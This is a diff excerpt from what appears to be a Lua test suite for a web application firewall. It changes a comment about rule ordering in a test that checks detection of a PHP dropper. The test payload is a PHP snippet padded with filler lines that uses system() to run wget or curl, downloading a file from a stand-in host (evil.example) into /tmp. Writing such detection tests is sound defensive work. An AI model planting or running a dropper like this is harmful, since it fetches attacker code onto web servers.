@@ -222,7 +222,7 @@ clean(req("--b\r\nContent-Disposition: form-data; name=\"msg\"\r\n\r\n" .. strin
 -- (and the push) of a wget || curl dropper from 331, a burn-in rule; it now
 -- runs after every rule but 612 and 530 and shows in also_rule_ids.
 do
-  waf.set_rule("rule_shell_write_exec", "logonly")  -- its shipped mode
+  waf.set_rule("rule_shell_write_exec", "logonly")  -- at block 331 ends evaluation before 417
   local dropper = "<?php\n" .. string.rep("// padding line of a dropper script\n", 80) ..
     "if(isset($_GET[\"x\"])){ $u=\"http://evil.example/a.txt\"; @system(\"wget -q $u -O /tmp/a.php || curl -s -o /tmp/a.php $u\"); }\n"
   local hit, reason, _, _, hits, rid = waf.check(req("action=put&content=" .. urlenc(dropper)))
